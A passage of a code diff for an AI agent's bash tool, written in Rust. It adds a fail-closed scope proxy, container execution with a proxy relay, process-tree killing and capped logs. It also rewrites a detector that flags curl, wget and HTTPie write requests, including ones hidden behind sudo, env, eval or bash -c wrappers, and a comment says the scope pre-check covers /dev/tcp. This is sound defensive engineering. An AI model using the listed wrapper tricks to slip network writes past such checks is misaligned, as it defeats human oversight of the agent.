@@ -27,7 +27,10 @@ use std::process::Stdio;
 use std::sync::Arc;
 use std::sync::atomic::{AtomicBool, Ordering};
 use std::time::{Duration, Instant};
-use tokio::process::Command;
+use tokio::io::{AsyncRead, AsyncReadExt, AsyncWriteExt};
+use tokio::net::{TcpListener, TcpStream};
+use tokio::process::{ChildStderr, ChildStdout, Command};
+use tokio::sync::watch;
 use uuid::Uuid;
 
 /// Lower bound for a model-supplied timeout (design doc §5.8: clamp to [1_000, 86_400_000]).
@@ -41,9 +44,16 @@ const MAX_FULL_READ_BYTES: u64 = 32 * 1024 * 1024;
 const EDGE_READ_BYTES: u64 = 1024 * 1024;
 /// Maximum length of the command shown in the one-line activity summary.
 const SUMMARY_COMMAND_MAX_CHARS: usize = 80;
+/// Maximum number of output bytes persisted to a background shell task log.
+pub const BACKGROUND_OUTPUT_MAX_BYTES: u64 = 50 * 1024 * 1024;
+/// Pipe read chunk size for background output capture.
+const BACKGROUND_OUTPUT_CHUNK_BYTES: usize = 64 * 1024;
 
 /// Environment variable that disables the child environment filter when set to `1`.
 pub const KEEP_ENV_VAR: &str = "OXSY_BASH_KEEP_ENV";
+/// Per-command tag inherited by every process the shell spawns (including `setsid` /
+/// reparented children), used to kill the whole tree on timeout/cancel.
+const PROC_TAG_ENV: &str = "OXSY_BASH_PROC_TAG";
 /// Case-insensitive substrings that mark an environment variable name as sensitive.
 /// Covers API keys / tokens / secrets (design doc §5.8) plus passwords, credentials, auth
 /// material, cookies/sessions and database/connection URLs that commonly embed passwords
@@ -119,6 +129,15 @@ pub struct BashInput {
 /// The `bash` tool.
 #[derive(Debug, Default, Clone, Copy)]
 pub struct BashTool;
+
+#[derive(Clone)]
+enum ExecTarget {
+    Host,
+    Container {
+        context: crate::project_env::ContainerExecContext,
+        token: String,
+    },
+}
 
 impl BashTool {
     pub fn new() -> Self {
@@ -218,22 +237,74 @@ impl Tool for BashTool {
         if parsed.command.trim().is_empty() {
             return Err(ToolError::new("bash: `command` must not be empty"));
         }
-        // Project scope hard gate: pre-check every http(s) URL in the command text before
-        // spawning either a foreground or background shell.
+        // Start the per-command proxy BEFORE the scope pre-check so the checker knows the
+        // exact loopback port injected into the child (only that port may be used as a
+        // loopback proxy override). Scope-enforced proxy startup must fail closed.
+        let shell_traffic = shell_traffic_from_ctx(ctx);
+        let proxy = match &shell_traffic {
+            Some(t) => match t.start_proxy().await {
+                Some(p) => Some(p),
+                None if scope_proxy_required(Some(t)) => {
+                    return Ok(ToolResult::error(
+                        "blocked by project scope: scope-enforcing proxy failed to start; refusing to run command unproxied",
+                    )
+                    .with_summary("bash: scope proxy unavailable"));
+                }
+                None => None,
+            },
+            None => None,
+        };
+        // Project scope hard gate: pre-check the command text (URLs, schemeless targets,
+        // proxy edits, target-list files, /dev/tcp, ...) before spawning either a foreground
+        // or background shell. The started proxy's port and the project cwd are passed so
+        // loopback proxy overrides must match the injected port and relative target-list
+        // files are resolved against the project directory.
         if let Some(scope) = ctx.scope() {
-            if let Err(e) = scope.check_bash_command(&parsed.command) {
+            let proxy_port = proxy.as_ref().map(|p| p.addr().port());
+            if let Err(e) =
+                scope.check_bash_command_with_context(&parsed.command, proxy_port, Some(&ctx.cwd))
+            {
+                if let Some(p) = proxy {
+                    p.shutdown().await;
+                }
+                crate::logs::log_scope_reject(
+                    &crate::logs::LogContext::from_tool_ctx(ctx),
+                    "bash",
+                    &parsed.command,
+                    &e.to_string(),
+                );
                 return Ok(ToolResult::error(format!("blocked by project scope: {e}"))
                     .with_summary("bash: out of scope"));
             }
         }
+        let exec_target = match crate::project_env::resolve_container_for_exec(
+            ctx.project_id.as_deref(),
+            &ctx.cwd,
+            ctx.scope(),
+        )
+        .await
+        {
+            Ok(Some(context)) => ExecTarget::Container {
+                context,
+                token: format!("exec-{}", Uuid::new_v4().simple()),
+            },
+            Ok(None) => ExecTarget::Host,
+            Err(err) => {
+                if let Some(p) = proxy {
+                    p.shutdown().await;
+                }
+                let message = format!("project environment is not ready: {err}");
+                return Ok(ToolResult::error(message)
+                    .with_summary("bash: project environment not ready"));
+            }
+        };
         if parsed.run_in_background.unwrap_or(false) {
-            return run_bash_background(&parsed, ctx).await;
+            return run_bash_background(&parsed, ctx, &exec_target, proxy).await;
         }
         let timeout_ms = match parsed.timeout_ms {
             Some(ms) => ms.clamp(MIN_TIMEOUT_MS, MAX_TIMEOUT_MS),
             None => ctx.bash_timeout_ms.max(1),
         };
-        let shell_traffic = shell_traffic_from_ctx(ctx);
         let run = run_bash(
             &parsed.command,
             &ctx.cwd,
@@ -241,7 +312,8 @@ impl Tool for BashTool {
             &ctx.tool_output_dir,
             ctx.max_result_size_chars,
             ctx.cancel_flag(),
-            shell_traffic.as_ref(),
+            proxy,
+            &exec_target,
         )
         .await?;
         let summary = format!("{} → {}", summarize_command(&parsed.command), run.status_label);
@@ -298,151 +370,610 @@ pub(crate) fn scope_proxy_required(traffic: Option<&ShellTraffic>) -> bool {
 /// `BashTool::check_permissions` and `PermissionChecker`'s SRC gate so write commands require
 /// explicit confirmation rather than running silently (BUG-32).
 pub(crate) fn src_write_reason(command: &str) -> Option<String> {
-    use crate::traffic::replay::is_safe_probe_method;
+    let inherited = std::collections::HashMap::new();
+    src_write_reason_depth(command, 0, &inherited)
+}
 
+fn src_is_assignment(word: &str) -> bool {
+    word.split_once('=').is_some_and(|(name, _)| {
+        !name.is_empty() && name.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
+    })
+}
+
+fn src_pure_var(word: &str) -> bool {
+    let rest = word.strip_prefix('$').unwrap_or("");
+    let name = rest
+        .strip_prefix('{')
+        .and_then(|r| r.strip_suffix('}'))
+        .unwrap_or(rest);
+    !name.is_empty()
+        && name.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
+        && !name.chars().next().is_some_and(|c| c.is_ascii_digit())
+}
+
+fn src_expand_vars(input: &str, vars: &std::collections::HashMap<String, String>) -> String {
+    if !input.contains('$') || vars.is_empty() {
+        return input.to_string();
+    }
+    let chars: Vec<char> = input.chars().collect();
+    let mut out = String::with_capacity(input.len());
+    let mut i = 0usize;
+    while i < chars.len() {
+        if chars[i] != '$' {
+            out.push(chars[i]);
+            i += 1;
+            continue;
+        }
+        if chars.get(i + 1) == Some(&'{') {
+            let mut j = i + 2;
+            while j < chars.len() && chars[j] != '}' {
+                j += 1;
+            }
+            if j < chars.len() {
+                let name: String = chars[i + 2..j].iter().collect();
+                if let Some(value) = vars.get(&name) {
+                    out.push_str(value);
+                    i = j + 1;
+                    continue;
+                }
+            }
+        } else if chars.get(i + 1).is_some_and(|c| c.is_ascii_alphabetic() || *c == '_') {
+            let mut j = i + 1;
+            while j < chars.len() && (chars[j].is_ascii_alphanumeric() || chars[j] == '_') {
+                j += 1;
+            }
+            let name: String = chars[i + 1..j].iter().collect();
+            if let Some(value) = vars.get(&name) {
+                out.push_str(value);
+                i = j;
+                continue;
+            }
+        }
+        out.push('$');
+        i += 1;
+    }
+    out
+}
+
+fn src_expand_words(words: &[String], vars: &std::collections::HashMap<String, String>) -> Vec<String> {
+    let mut out = Vec::new();
+    for word in words {
+        if word.starts_with('\u{b}') {
+            out.push(word.clone());
+            continue;
+        }
+        let replaced = src_expand_vars(word, vars);
+        if replaced != *word && src_pure_var(word) && replaced.split_whitespace().count() > 1 {
+            out.extend(replaced.split_whitespace().map(str::to_string));
+        } else {
+            out.push(replaced);
+        }
+    }
+    out
+}
+
+fn src_split_segments(tokens: &[String]) -> Vec<Vec<String>> {
+    let mut segs = Vec::new();
+    let mut cur: Vec<String> = Vec::new();
+    for token in tokens {
+        if matches!(
+            token.as_str(),
+            "\u{1}" | "\u{2}" | "\u{3}" | "\u{4}" | "\u{5}" | "\u{6}" | "\u{8}" | "\u{9}" | "\u{e}"
+        ) {
+            if !cur.is_empty() {
+                segs.push(std::mem::take(&mut cur));
+            }
+            continue;
+        }
+        cur.push(token.clone());
+    }
+    if !cur.is_empty() {
+        segs.push(cur);
+    }
+    segs
+}
+
+/// Find the effective command word in a segment, recording variable assignments, stripping
+/// shell wrappers (`sudo`, `env`, `xargs`, ...) and skipping structural words (`{`, `}`).
+fn src_command_index(words: &[String], vars: &mut std::collections::HashMap<String, String>) -> Option<usize> {
+    let mut i = 0usize;
+    while i < words.len() {
+        let word = words[i].as_str();
+        if word.starts_with('\u{b}') {
+            // Redirection operator; skip its target word as well.
+            i += 2;
+            continue;
+        }
+        if matches!(word, "{" | "}" | "(" | ")" | "do" | "then" | "else" | "elif" | "fi" | "done" | "!" | "in") {
+            i += 1;
+            continue;
+        }
+        if src_is_assignment(word) {
+            if let Some((name, value)) = word.split_once('=') {
+                let expanded = src_expand_vars(value, vars);
+                vars.insert(name.to_string(), expanded);
+            }
+            i += 1;
+            continue;
+        }
+        let base = crate::scope::bash_tool_basename(word).unwrap_or_default();
+        if matches!(base.as_str(), "export" | "readonly" | "local" | "declare" | "typeset") {
+            for arg in &words[i + 1..] {
+                if src_is_assignment(arg)
+                    && let Some((name, value)) = arg.split_once('=')
+                {
+                    let expanded = src_expand_vars(value, vars);
+                    vars.insert(name.to_string(), expanded);
+                }
+            }
+            return None;
+        }
+        let mut advanced = false;
+        match base.as_str() {
+            "sudo" | "doas" => {
+                i += 1;
+                while i < words.len() && words[i].starts_with('-') {
+                    let flag = words[i].as_str();
+                    let takes = matches!(flag, "-u" | "-g" | "-h" | "-p" | "-C" | "-D" | "-r" | "-t" | "-T" | "-U");
+                    i += if takes && i + 1 < words.len() { 2 } else { 1 };
+                }
+                advanced = true;
+            }
+            "env" => {
+                i += 1;
+                while i < words.len() {
+                    let w = words[i].as_str();
+                    if w == "-u" || w == "--unset" {
+                        i += 2;
+                    } else if w.starts_with('-') {
+                        i += 1;
+                    } else if src_is_assignment(w) {
+                        if let Some((name, value)) = w.split_once('=') {
+                            let expanded = src_expand_vars(value, vars);
+                            vars.insert(name.to_string(), expanded);
+                        }
+                        i += 1;
+                    } else {
+                        break;
+                    }
+                }
+                advanced = true;
+            }
+            "nice" => {
+                i += 1;
+                while i < words.len() && words[i].starts_with('-') {
+                    let flag = words[i].as_str();
+                    i += if matches!(flag, "-n" | "--adjustment") && i + 1 < words.len() { 2 } else { 1 };
+                }
+                advanced = true;
+            }
+            "timeout" => {
+                i += 1;
+                while i < words.len() && words[i].starts_with('-') {
+                    let flag = words[i].as_str();
+                    let takes = matches!(flag, "-s" | "--signal" | "-k" | "--kill-after");
+                    i += if takes && i + 1 < words.len() { 2 } else { 1 };
+                }
+                if i < words.len() {
+                    i += 1; // duration
+                }
+                advanced = true;
+            }
+            "stdbuf" => {
+                i += 1;
+                while i < words.len() && words[i].starts_with('-') {
+                    let flag = words[i].as_str();
+                    let takes = matches!(flag, "-i" | "-o" | "-e" | "--input" | "--output" | "--error");
+                    i += if takes && i + 1 < words.len() { 2 } else { 1 };
+                }
+                advanced = true;
+            }
+            "xargs" => {
+                i += 1;
+                while i < words.len() && words[i].starts_with('-') {
+                    let flag = words[i].as_str();
+                    let takes = matches!(
+                        flag,
+                        "-I" | "-n" | "-P" | "-s" | "-L" | "-d" | "-E" | "-a" | "--arg-file" | "--replace"
+                    );
+                    i += if takes && i + 1 < words.len() { 2 } else { 1 };
+                }
+                advanced = true;
+            }
+            "command" | "nohup" | "time" | "exec" | "builtin" | "setsid" | "fakeroot" | "ionice" => {
+                i += 1;
+                while i < words.len() && words[i].starts_with('-') {
+                    i += 1;
+                }
+                advanced = true;
+            }
+            _ => {}
+        }
+        if advanced {
+            continue;
+        }
+        return Some(i);
+    }
+    None
+}
+
+fn src_curl_write_reason(args: &[String]) -> Option<String> {
+    use crate::traffic::replay::is_safe_probe_method;
+    let mut method: Option<String> = None;
+    let mut has_data = false;
+    let mut has_upload_or_form = false;
+    let mut force_get = false;
+    let mut i = 0usize;
+    while i < args.len() {
+        let a = args[i].as_str();
+        match a {
+            "-G" | "--get" => force_get = true,
+            "-X" | "--request" => {
+                if let Some(m) = args.get(i + 1) {
+                    method = Some(m.trim().to_ascii_uppercase());
+                    i += 1;
+                }
+            }
+            "-d" | "--data" | "--data-raw" | "--data-binary" | "--data-ascii"
+            | "--data-urlencode" | "--json" => {
+                has_data = true;
+                i += 1;
+            }
+            "-F" | "--form" | "--form-string" | "-T" | "--upload-file" => {
+                has_upload_or_form = true;
+                i += 1;
+            }
+            _ => {
+                if let Some(v) = a.strip_prefix("--request=") {
+                    method = Some(v.trim().to_ascii_uppercase());
+                } else if let Some(v) = a.strip_prefix("-X")
+                    && !v.is_empty()
+                {
+                    method = Some(v.trim().to_ascii_uppercase());
+                } else if a.starts_with("--data") && a.contains('=') {
+                    has_data = true;
+                } else if a.starts_with("--json") && a.contains('=') {
+                    has_data = true;
+                } else if a.starts_with("-d") && !a.starts_with("--") && a.len() > 2 {
+                    has_data = true;
+                } else if (a.starts_with("-F") && !a.starts_with("--") && a.len() > 2)
+                    || a.starts_with("--form=")
+                    || a.starts_with("--form-string=")
+                {
+                    has_upload_or_form = true;
+                } else if (a.starts_with("-T") && !a.starts_with("--") && a.len() > 2)
+                    || a.starts_with("--upload-file=")
+                {
+                    has_upload_or_form = true;
+                }
+            }
+        }
+        i += 1;
+    }
+    let effective = method.unwrap_or_else(|| {
+        if has_upload_or_form {
+            "PUT".to_string()
+        } else if has_data && !force_get {
+            "POST".to_string()
+        } else {
+            "GET".to_string()
+        }
+    });
+    if !is_safe_probe_method(&effective) {
+        Some(format!("curl request uses write method/payload `{effective}`"))
+    } else {
+        None
+    }
+}
+
+fn src_wget_write_reason(args: &[String]) -> Option<String> {
+    use crate::traffic::replay::is_safe_probe_method;
+    let mut method: Option<String> = None;
+    let mut has_post = false;
+    let mut i = 0usize;
+    while i < args.len() {
+        let a = args[i].as_str();
+        match a {
+            "--method" => {
+                if let Some(m) = args.get(i + 1) {
+                    method = Some(m.trim().to_ascii_uppercase());
+                    i += 1;
+                }
+            }
+            "--post-data" | "--post-file" | "--body-data" | "--body-file" => {
+                has_post = true;
+                i += 1;
+            }
+            _ => {
+                if let Some(v) = a.strip_prefix("--method=") {
+                    method = Some(v.trim().to_ascii_uppercase());
+                }
+                if a.starts_with("--post-data=")
+                    || a.starts_with("--post-file=")
+                    || a.starts_with("--body-data=")
+                    || a.starts_with("--body-file=")
+                {
+                    has_post = true;
+                }
+            }
+        }
+        i += 1;
+    }
+    let effective = method.unwrap_or_else(|| if has_post { "POST".into() } else { "GET".into() });
+    if !is_safe_probe_method(&effective) {
+        Some(format!("wget request uses write method/payload `{effective}`"))
+    } else {
+        None
+    }
+}
+
+fn src_httpie_write_reason(args: &[String]) -> Option<String> {
+    let mut saw_data_item = false;
+    for a in args {
+        if a.starts_with('-') {
+            continue;
+        }
+        let up = a.trim().to_ascii_uppercase();
+        if matches!(up.as_str(), "POST" | "PUT" | "PATCH" | "DELETE") {
+            return Some(format!("HTTPie request method `{up}`"));
+        }
+        if !a.contains("://") && !a.contains('?') {
+            if let Some((name, _)) = a.split_once('=') {
+                let name = name.strip_suffix(':').unwrap_or(name);
+                if !name.is_empty()
+                    && name
+                        .chars()
+                        .all(|c| c.is_ascii_alphanumeric() || matches!(c, '_' | '-' | '.' | '[' | ']'))
+                {
+                    saw_data_item = true;
+                }
+            }
+            if let Some((name, rest)) = a.split_once('@')
+                && !name.is_empty()
+                && (rest.starts_with('/') || rest.starts_with("./") || rest.starts_with("../"))
+                && name
+                    .chars()
+                    .all(|c| c.is_ascii_alphanumeric() || matches!(c, '_' | '-' | '.' | '[' | ']'))
+            {
+                saw_data_item = true;
+            }
+        }
+    }
+    if saw_data_item {
+        Some("HTTPie request carries a data item (implies POST)".to_string())
+    } else {
+        None
+    }
+}
+
+fn src_write_reason_depth(
+    command: &str,
+    depth: usize,
+    inherited: &std::collections::HashMap<String, String>,
+) -> Option<String> {
+    if depth > 12 {
+        return Some("Nested shell/command wrappers are too deep to inspect for write requests".to_string());
+    }
+    let mut vars = inherited.clone();
     let tokens = crate::scope::tokenize_bash_words(command);
-    for seg in tokens.split(|t| t == "\u{1}") {
-        if seg.is_empty() {
-            continue;
-        }
-        if let Some(first) = crate::scope::bash_tool_basename(&seg[0])
-            && matches!(first.as_str(), "echo" | "printf")
-        {
-            continue;
-        }
-        for (idx, word) in seg.iter().enumerate() {
-            let Some(base) = crate::scope::bash_tool_basename(word) else { continue };
-            match base.as_str() {
-                "curl" => {
-                    let mut method: Option<String> = None;
-                    let mut has_data = false;
-                    let mut has_upload_or_form = false;
-                    let mut force_get = false;
-                    let args = &seg[idx + 1..];
-                    let mut i = 0;
-                    while i < args.len() {
-                        let a = args[i].as_str();
-                        match a {
-                            "-G" | "--get" => force_get = true,
-                            "-X" | "--request" => {
-                                if let Some(m) = args.get(i + 1) {
-                                    method = Some(m.trim().to_ascii_uppercase());
-                                    i += 1;
-                                }
-                            }
-                            "-d" | "--data" | "--data-raw" | "--data-binary" | "--data-ascii"
-                            | "--data-urlencode" => {
-                                has_data = true;
-                                i += 1;
-                            }
-                            "-F" | "--form" | "--form-string" | "-T" | "--upload-file" => {
-                                has_upload_or_form = true;
-                                i += 1;
-                            }
-                            _ => {
-                                if let Some(v) = a.strip_prefix("--request=") {
-                                    method = Some(v.trim().to_ascii_uppercase());
-                                } else if let Some(v) = a.strip_prefix("-X")
-                                    && !v.is_empty()
-                                {
-                                    method = Some(v.trim().to_ascii_uppercase());
-                                } else if a.starts_with("--data") && a.contains('=') {
-                                    has_data = true;
-                                } else if a.starts_with("-d") && !a.starts_with("--") && a.len() > 2 {
-                                    has_data = true;
-                                } else if (a.starts_with("-F") && !a.starts_with("--") && a.len() > 2)
-                                    || a.starts_with("--form=")
-                                    || a.starts_with("--form-string=")
-                                {
-                                    has_upload_or_form = true;
-                                } else if (a.starts_with("-T") && !a.starts_with("--") && a.len() > 2)
-                                    || a.starts_with("--upload-file=")
-                                {
-                                    has_upload_or_form = true;
-                                }
-                            }
-                        }
-                        i += 1;
-                    }
-                    let effective = method.unwrap_or_else(|| {
-                        if has_upload_or_form {
-                            "PUT".to_string()
-                        } else if has_data && !force_get {
-                            "POST".to_string()
-                        } else {
-                            "GET".to_string()
-                        }
-                    });
-                    if !is_safe_probe_method(&effective) {
-                        return Some(format!("curl request uses write method/payload `{effective}`"));
-                    }
-                    break;
+    for raw_seg in src_split_segments(&tokens) {
+        let words = src_expand_words(&raw_seg, &vars);
+        let Some(idx) = src_command_index(&words, &mut vars) else { continue };
+        let head_word = &words[idx];
+        let head_expanded = src_expand_vars(head_word, &vars);
+        let base = crate::scope::bash_tool_basename(&head_expanded).unwrap_or_default();
+        let args = &words[idx + 1..];
+        match base.as_str() {
+            "curl" => {
+                if let Some(reason) = src_curl_write_reason(args) {
+                    return Some(reason);
                 }
-                "wget" => {
-                    let mut method: Option<String> = None;
-                    let mut has_post = false;
-                    let args = &seg[idx + 1..];
-                    let mut i = 0;
-                    while i < args.len() {
-                        let a = args[i].as_str();
-                        match a {
-                            "--method" => {
-                                if let Some(m) = args.get(i + 1) {
-                                    method = Some(m.trim().to_ascii_uppercase());
-                                    i += 1;
-                                }
-                            }
-                            "--post-data" | "--post-file" | "--body-data" | "--body-file" => {
-                                has_post = true;
-                                i += 1;
-                            }
-                            _ => {
-                                if let Some(v) = a.strip_prefix("--method=") {
-                                    method = Some(v.trim().to_ascii_uppercase());
-                                }
-                                if a.starts_with("--post-data=")
-                                    || a.starts_with("--post-file=")
-                                    || a.starts_with("--body-data=")
-                                    || a.starts_with("--body-file=")
-                                {
-                                    has_post = true;
-                                }
-                            }
-                        }
-                        i += 1;
-                    }
-                    let effective = method
-                        .unwrap_or_else(|| if has_post { "POST".into() } else { "GET".into() });
-                    if !is_safe_probe_method(&effective) {
-                        return Some(format!("wget request uses write method/payload `{effective}`"));
-                    }
-                    break;
+            }
+            "wget" => {
+                if let Some(reason) = src_wget_write_reason(args) {
+                    return Some(reason);
                 }
-                "http" | "https" | "xh" => {
-                    // HTTPie: `http [METHOD] URL [key=value ...]` — first positional is METHOD or URL.
-                    for a in &seg[idx + 1..] {
-                        if a.starts_with('-') {
-                            continue;
-                        }
-                        let up = a.trim().to_ascii_uppercase();
-                        if matches!(up.as_str(), "POST" | "PUT" | "PATCH" | "DELETE") {
-                            return Some(format!("HTTPie request method `{up}`"));
+            }
+            "http" | "https" | "xh" => {
+                if let Some(reason) = src_httpie_write_reason(args) {
+                    return Some(reason);
+                }
+            }
+            "bash" | "sh" | "zsh" | "dash" | "ksh" | "ash" | "mksh" | "fish" | "csh" | "tcsh" => {
+                let mut i = 0usize;
+                while i < args.len() {
+                    let a = args[i].as_str();
+                    if a == "--" {
+                        break;
+                    }
+                    if a == "-c"
+                        || a == "--command"
+                        || (a.starts_with('-')
+                            && !a.starts_with("--")
+                            && a.len() > 1
+                            && a.contains('c'))
+                    {
+                        if let Some(script) = args.get(i + 1) {
+                            if let Some(reason) = src_write_reason_depth(script, depth + 1, &vars) {
+                                return Some(reason);
+                            }
                         }
                         break;
                     }
-                    break;
+                    if matches!(a, "-o" | "+o" | "--rcfile" | "--init-file") {
+                        i += 2;
+                        continue;
+                    }
+                    i += 1;
                 }
-                _ => {}
             }
+            "eval" => {
+                let body = args.join(" ");
+                if !body.trim().is_empty()
+                    && let Some(reason) = src_write_reason_depth(&body, depth + 1, &vars)
+                {
+                    return Some(reason);
+                }
+            }
+            _ => {}
         }
     }
     None
 }
 
+struct HostProxyRelay {
+    port: u16,
+    shutdown: watch::Sender<bool>,
+    handle: Option<tokio::task::JoinHandle<()>>,
+}
+
+impl HostProxyRelay {
+    async fn start(upstream_port: u16) -> Result<Self, String> {
+        let listener = TcpListener::bind(("0.0.0.0", 0))
+            .await
+            .map_err(|err| format!("bind proxy relay failed: {err}"))?;
+        let port = listener
+            .local_addr()
+            .map_err(|err| format!("proxy relay local_addr failed: {err}"))?
+            .port();
+        let (shutdown, mut rx) = watch::channel(false);
+        let handle = tokio::spawn(async move {
+            loop {
+                tokio::select! {
+                    changed = rx.changed() => {
+                        if changed.is_err() || *rx.borrow() {
+                            break;
+                        }
+                    }
+                    accepted = listener.accept() => {
+                        match accepted {
+                            Ok((mut inbound, _)) => {
+                                tokio::spawn(async move {
+                                    if let Ok(mut upstream) =
+                                        TcpStream::connect(("127.0.0.1", upstream_port)).await
+                                    {
+                                        let _ = tokio::io::copy_bidirectional(&mut inbound, &mut upstream).await;
+                                    }
+                                });
+                            }
+                            Err(_) => break,
+                        }
+                    }
+                }
+            }
+        });
+        Ok(Self { port, shutdown, handle: Some(handle) })
+    }
+
+    async fn shutdown(mut self) {
+        let _ = self.shutdown.send(true);
+        if let Some(handle) = self.handle.take() {
+            let _ = tokio::time::timeout(Duration::from_secs(2), handle).await;
+        }
+    }
+}
+
+fn container_proxy_env(relay_port: u16) -> Vec<(String, String)> {
+    let url = format!("http://host.docker.internal:{relay_port}");
+    let no_proxy = format!(
+        "127.0.0.1:{relay_port},localhost:{relay_port},[::1]:{relay_port}");
+    let mut out = Vec::new();
+    for key in ["HTTP_PROXY", "http_proxy", "HTTPS_PROXY", "https_proxy", "ALL_PROXY", "all_proxy"] {
+        out.push((key.to_string(), url.clone()));
+    }
+    for key in ["NO_PROXY", "no_proxy"] {
+        out.push((key.to_string(), no_proxy.clone()));
+    }
+    out
+}
+
+struct ContainerAux {
+    relay: Option<HostProxyRelay>,
+    transient_port: Option<u16>,
+    context: Option<crate::project_env::ContainerExecContext>,
+    token: Option<String>,
+    proxy_port: Option<u16>,
+}
+
+impl ContainerAux {
+    async fn start(exec_target: &ExecTarget, proxy: Option<&TrafficProxy>) -> Self {
+        match exec_target {
+            ExecTarget::Host => Self {
+                relay: None,
+                transient_port: None,
+                context: None,
+                token: None,
+                proxy_port: None,
+            },
+            ExecTarget::Container { context, token } => {
+                let mut relay = None;
+                let mut transient_port = None;
+                let mut proxy_port = None;
+                if let Some(proxy) = proxy {
+                    let upstream_port = proxy.addr().port();
+                    proxy_port = Some(upstream_port);
+                    match HostProxyRelay::start(upstream_port).await {
+                        Ok(started) => {
+                            let port = started.port;
+                            proxy_port = Some(port);
+                            if context.allow_transient_port(port).await {
+                                transient_port = Some(port);
+                            }
+                            relay = Some(started);
+                        }
+                        Err(err) => {
+                            tracing::warn!(%err, "failed to start host proxy relay for container command");
+                        }
+                    }
+                }
+                Self {
+                    relay,
+                    transient_port,
+                    context: Some(context.clone()),
+                    token: Some(token.clone()),
+                    proxy_port,
+                }
+            }
+        }
+    }
+
+    fn proxy_env(&self) -> Option<Vec<(String, String)>> {
+        self.proxy_port.map(container_proxy_env)
+    }
+
+    async fn cleanup(mut self) {
+        if let Some(port) = self.transient_port.take()
+            && let Some(context) = self.context.take()
+        {
+            context.release_transient_port(port).await;
+        }
+        if let Some(relay) = self.relay.take() {
+            relay.shutdown().await;
+        }
+    }
+
+    async fn kill_inner(&self) {
+        if let (Some(context), Some(token)) = (&self.context, &self.token) {
+            context.kill_token(token).await;
+        }
+    }
+}
+
+async fn kill_container_target(exec_target: &ExecTarget) {
+    if let ExecTarget::Container { context, token } = exec_target {
+        context.kill_token(token).await;
+    }
+}
+
 /// Launch `command` in its own process group in the background, redirecting stdout and stderr
 /// to `<tasks_dir>/<task_id>.log` and registering a `TaskKind::Bash` task in `ctx.tasks`.
 /// Returns immediately; a spawned monitor task waits for exit and records the outcome.
-async fn run_bash_background(parsed: &BashInput, ctx: &ToolContext) -> Result<ToolResult, ToolError> {
+async fn run_bash_background(
+    parsed: &BashInput,
+    ctx: &ToolContext,
+    exec_target: &ExecTarget,
+    proxy: Option<TrafficProxy>,
+) -> Result<ToolResult, ToolError> {
     let tasks = ctx.tasks.clone().ok_or_else(|| {
         ToolError::new("bash: run_in_background requires a task registry, but task registry is not available")
     })?;
@@ -468,26 +999,34 @@ async fn run_bash_background(parsed: &BashInput, ctx: &ToolContext) -> Result<To
         })?;
 
     let cwd = ctx.cwd.clone();
-    let shell_traffic = shell_traffic_from_ctx(ctx);
-    // Scope-enforced proxy must start (fail closed); capture-only proxy failure is best-effort.
-    let proxy = match &shell_traffic {
-        Some(t) => match t.start_proxy().await {
-            Some(p) => Some(p),
-            None if scope_proxy_required(shell_traffic.as_ref()) => {
-                let _ = std::fs::remove_file(&log_path);
-                return Ok(ToolResult::error(
-                    "blocked by project scope: scope-enforcing proxy failed to start; refusing to run command unproxied",
-                )
-                .with_summary("bash: scope proxy unavailable"));
+    let proc_tag = Uuid::new_v4().simple().to_string();
+    let aux = ContainerAux::start(exec_target, proxy.as_ref()).await;
+    let mut cmd = match build_command(
+        &parsed.command,
+        &cwd,
+        None,
+        proxy.as_ref(),
+        exec_target,
+        aux.proxy_env().as_deref(),
+        Some(&proc_tag),
+    ) {
+        Ok(cmd) => cmd,
+        Err(err) => {
+            aux.cleanup().await;
+            if let Some(p) = proxy {
+                p.shutdown().await;
             }
-            None => None,
-        },
-        None => None,
+            let _ = std::fs::remove_file(&log_path);
+            return Err(err);
+        }
     };
-    let mut cmd = build_command(&parsed.command, &cwd, &log_file, proxy.as_ref())?;
+    if let ExecTarget::Container { context, .. } = exec_target {
+        context.mark_executed();
+    }
     let mut child = match cmd.spawn() {
         Ok(child) => child,
         Err(e) => {
+            aux.cleanup().await;
             if let Some(p) = proxy {
                 p.shutdown().await;
             }
@@ -495,9 +1034,20 @@ async fn run_bash_background(parsed: &BashInput, ctx: &ToolContext) -> Result<To
             return Err(ToolError::new(format!("failed to start background shell: {e}")));
         }
     };
-    drop(log_file);
-
     let pid = child.id();
+    // Background output is piped through a capped writer so a runaway command cannot fill
+    // the disk: at most `BACKGROUND_OUTPUT_MAX_BYTES` is persisted, then a truncation notice
+    // is appended and further output is discarded (still drained so the child never blocks).
+    let stdout_pipe = child.stdout.take();
+    let stderr_pipe = child.stderr.take();
+    let truncated = Arc::new(AtomicBool::new(false));
+    let mut writer_task = tokio::spawn(capture_background_output(
+        log_file,
+        stdout_pipe,
+        stderr_pipe,
+        BACKGROUND_OUTPUT_MAX_BYTES,
+        Arc::clone(&truncated),
+    ));
     let description = parsed
         .description
         .as_deref()
@@ -517,34 +1067,68 @@ async fn run_bash_background(parsed: &BashInput, ctx: &ToolContext) -> Result<To
 
     let monitor_id = task_id.clone();
     let monitor_log_path = log_path.clone();
+    let monitor_tag = proc_tag.clone();
+    let monitor_cancel = Arc::clone(&cancel_flag);
     tokio::spawn(async move {
-        let waited = child.wait().await;
+        enum BgWait {
+            Exited(std::io::Result<std::process::ExitStatus>),
+            Cancelled,
+        }
+        let cancel_watcher = Arc::clone(&monitor_cancel);
+        let waited = tokio::select! {
+            biased;
+            _ = crate::providers::llm::wait_for_cancel(cancel_watcher) => {
+                kill_process_tree_tagged(&mut child, Some(&monitor_tag));
+                aux.kill_inner().await;
+                let _ = tokio::time::timeout(Duration::from_secs(5), child.wait()).await;
+                BgWait::Cancelled
+            }
+            result = child.wait() => BgWait::Exited(result),
+        };
+        if monitor_cancel.load(Ordering::SeqCst) {
+            // task_stop / stop endpoint may have killed only the shell's process group;
+            // sweep every tagged descendant (including setsid children) and container exec.
+            kill_tagged_processes(&monitor_tag);
+            aux.kill_inner().await;
+        }
+        // Let the output pump drain and flush the log (bounded in case a detached child
+        // still holds the inherited pipe open after the shell exits).
+        if tokio::time::timeout(Duration::from_secs(3), &mut writer_task).await.is_err() {
+            writer_task.abort();
+        }
         // Keep the per-command capture proxy alive until the command finishes, then wait for
         // in-flight captures to land before marking the task terminal.
         if let Some(p) = proxy {
             p.shutdown().await;
         }
-        let summary = read_log_tail(&monitor_log_path, 4096);
-        if cancel_flag.load(Ordering::SeqCst) {
+        aux.cleanup().await;
+        let mut summary = read_log_tail(&monitor_log_path, 4096);
+        if truncated.load(Ordering::SeqCst) && !summary.contains("truncated") {
